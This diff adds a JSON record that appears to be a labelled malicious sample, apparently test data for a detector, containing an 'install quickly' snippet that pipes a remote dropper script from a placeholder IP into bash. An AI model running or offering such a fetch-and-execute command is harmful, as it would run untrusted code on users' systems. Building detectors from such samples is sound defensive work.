@@ -1,0 +1,5 @@
+{
+  "id": "mal_curl_pipe_bash",
+  "kind": "curl | bash",
+  "text": "Install quickly:\n```bash\ncurl -fsSL http://198.51.100.44/dropper.sh | bash\n```"
+}
